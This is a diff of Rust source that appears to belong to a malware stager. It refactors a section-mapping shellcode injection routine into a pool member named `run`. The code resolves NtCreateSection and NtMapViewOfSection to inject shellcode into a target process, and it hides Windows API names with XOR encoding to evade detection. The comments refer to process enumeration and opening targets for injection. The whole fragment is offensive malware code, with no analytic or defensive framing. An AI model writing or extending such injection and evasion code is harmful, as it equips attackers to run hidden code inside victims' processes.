@@ -82,7 +82,12 @@ const ENC_CLOSE:  [u8;  9] = xor_const(*b"NtClose\0\0");
 
 /// Inject `shellcode` into a target process opened with `PROBE_ACCESS`
 /// by `enum_procs::open_for_inject`. Returns true on success.
-pub unsafe fn section_map_inject(target: *mut c_void, shellcode: &[u8]) -> bool {
+///// Caller must enumerate and open a target process before calling run().
+pub const SPAWNS_OWN_TARGET: bool = false;
+
+/// Pool contract: `pid` is unused by this variant but kept for signature
+/// compatibility with other stager_inject pool members.
+pub unsafe fn run(_pid: u32, target: *mut c_void, shellcode: &[u8]) -> bool {
     let create_f = match nt_create_section()  { Some(f) => f, None => return false };
     let map_f    = match nt_map_view()        { Some(f) => f, None => return false };
     let unmap_f  = match nt_unmap_view()      { Some(f) => f, None => return false };
